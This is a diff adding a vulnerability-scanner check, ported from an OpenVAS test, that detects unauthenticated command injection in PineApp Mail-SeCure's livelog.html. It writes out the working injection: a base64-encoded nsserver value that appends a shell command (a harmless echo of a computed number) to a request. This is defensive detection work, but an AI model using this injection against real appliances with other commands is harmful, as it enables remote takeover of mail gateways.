@@ -1,0 +1,130 @@
+# PineApp Mail-SeCure 3.70 — livelog.html remote command injection (no CVE; BID 61473)
+#
+# livelog.html of PineApp Mail-SeCure passes the base64-decoded nsserver parameter to a shell, so a request
+# that appends ";<command>" to the name server runs a command as the appliance's web user.
+#
+# Detection (QoD 97):
+#   1. GET / must mention PineApp (the appliance web interface, port 7443 by default).
+#   2. GET /livelog.html?cmd=nslookup&nstype=QQo=&hostip=MTI3LjAuMC4xCg==&nsserver=<base64>, where the decoded
+#      nsserver is "127.0.0.1;echo NOCTIS$((A-B))" with A and B random six-digit numbers. Only a server that
+#      ran the command prints NOCTIS followed by the difference A-B, a value that is never sent, so a page that
+#      reflects the request cannot match. If the shell lacks $((..)), the proof is retried with `expr A - B`.
+# The command only prints a number; nothing is written on the target. Because it executes a command the feed
+# is tagged intrusive (category rce).
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_pineapp_mailsecure_61473.nasl. Differences: the NASL runs `id` and
+# matches uid=/gid=; this feed prints a computed value instead, and also targets the default port 7443.
+uid: 6a0f3c52-8d1e-4b7a-9c64-3e5d2b81f7a1
+name: "PineApp Mail-SeCure livelog.html command injection"
+description: |
+  livelog.html of PineApp Mail-SeCure decodes its base64 nsserver parameter and passes it to a shell, which
+  lets an unauthenticated attacker run operating system commands on the appliance.
+
+  The check first requests the home page and continues only when it mentions PineApp. It then requests
+  livelog.html with an nsserver value that appends a command printing NOCTIS followed by the difference of two
+  random numbers, computed by the shell (and, if that gives no proof, by expr). The finding fires only when
+  that difference comes back, which proves the command ran; a page that echoes the request cannot produce it.
+  The command only prints a number and writes nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [pineapp, mail-secure, mail-gateway, rce, command-injection, pre-auth, intrusive]
+services: [http, https]
+ports: [7443]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/61473"
+  # OpenVAS/Greenbone NASL 2013/gb_pineapp_mailsecure_61473.nasl
+
+steps:
+  - id: build
+    action: script
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      let d = a - b;
+      let pre = "/livelog.html?cmd=nslookup&nstype=QQo=&hostip=MTI3LjAuMC4xCg==&nsserver=";
+      let e1 = base64_encode("127.0.0.1;echo NOCTIS$((" + a + "-" + b + "))\n");
+      let e2 = base64_encode("127.0.0.1;echo NOCTIS`expr " + a + " - " + b + "`\n");
+      e1 = str_replace(str_replace(str_replace(e1, "+", "%2B"), "/", "%2F"), "=", "%3D");
+      e2 = str_replace(str_replace(str_replace(e2, "+", "%2B"), "/", "%2F"), "=", "%3D");
+      #{ want: "NOCTIS" + d, p1: pre + e1, p2: pre + e2 }
+    store_as: q
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: gate
+    action: script
+    code: |
+      #{ ok: type_of(home.body) == "string" && stridx(home.body, "PineApp") >= 0 }
+    store_as: gate
+
+  - id: run1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{q.p1}}"
+    condition: "gate.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r1
+
+  - id: run2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{q.p2}}"
+    condition: 'gate.ok && !(r1.status == 200 && type_of(r1.body) == "string" && stridx(r1.body, q.want) >= 0)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r2
+
+  - id: check
+    action: script
+    code: |
+      let b1 = if type_of(r1.body) == "string" { r1.body } else { "" };
+      let b2 = if type_of(r2.body) == "string" { r2.body } else { "" };
+      #{ ok: (r1.status == 200 && stridx(b1, q.want) >= 0) || (r2.status == 200 && stridx(b2, q.want) >= 0) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "PineApp Mail-SeCure livelog.html command injection"
+        description: "livelog.html of PineApp Mail-SeCure ran a shell command injected through the nsserver parameter: the page printed the difference of two random numbers that was computed on the server and never sent, which proves unauthenticated command execution."
+        remediation: "Apply the vendor fix for PineApp Mail-SeCure and keep the appliance web interface off untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET livelog.html with an injected echo NOCTIS<A-B> returned the server-computed value {{q.want}}"
+      stop: true
